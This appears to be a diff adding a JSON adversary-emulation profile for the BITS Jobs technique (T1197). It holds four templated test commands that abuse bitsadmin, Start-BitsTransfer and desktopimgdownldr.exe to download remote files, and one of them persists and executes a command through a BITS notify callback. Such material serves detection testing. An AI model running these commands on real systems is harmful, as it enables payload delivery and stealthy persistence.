@@ -1,0 +1,50 @@
+{
+  "profile_id": "profile_t1197",
+  "name": "T1197: BITS Jobs",
+  "tactical_phase": "Host Validation",
+  "source": "Automated ART Bulk Ingestion",
+  "description": "Targeted validation profile for technique T1197.",
+  "technique_ids": [
+    "T1197"
+  ],
+  "chain_sequence": [
+    1,
+    2,
+    3,
+    4
+  ],
+  "test_manifest": [
+    {
+      "technique_id": "T1197",
+      "technique_name": "BITS Jobs",
+      "name": "Bitsadmin Download (cmd)",
+      "auto_generated_guid": "3c73d728-75fb-4180-a12f-6712864d7421",
+      "executor": "command_prompt",
+      "command": "bitsadmin.exe /transfer /Download /priority Foreground #{remote_file} #{local_file}\n"
+    },
+    {
+      "technique_id": "T1197",
+      "technique_name": "BITS Jobs",
+      "name": "Bitsadmin Download (PowerShell)",
+      "auto_generated_guid": "f63b8bc4-07e5-4112-acba-56f646f3f0bc",
+      "executor": "powershell",
+      "command": "Start-BitsTransfer -Priority foreground -Source #{remote_file} -Destination #{local_file}\n"
+    },
+    {
+      "technique_id": "T1197",
+      "technique_name": "BITS Jobs",
+      "name": "Persist, Download, & Execute",
+      "auto_generated_guid": "62a06ec5-5754-47d2-bcfc-123d8314c6ae",
+      "executor": "command_prompt",
+      "command": "bitsadmin.exe /create #{bits_job_name}\nbitsadmin.exe /addfile #{bits_job_name} #{remote_file} #{local_file}\nbitsadmin.exe /setnotifycmdline #{bits_job_name} #{command_path} NULL\nbitsadmin.exe /resume #{bits_job_name}\nping -n 5 127.0.0.1 >nul 2>&1\nbitsadmin.exe /complete #{bits_job_name}\n"
+    },
+    {
+      "technique_id": "T1197",
+      "technique_name": "BITS Jobs",
+      "name": "Bits download using desktopimgdownldr.exe (cmd)",
+      "auto_generated_guid": "afb5e09e-e385-4dee-9a94-6ee60979d114",
+      "executor": "command_prompt",
+      "command": "set \"#{download_path}\" && cmd /c desktopimgdownldr.exe /lockscreenurl:#{remote_file} /eventName:desktopimgdownldr\n"
+    }
+  ]
+}
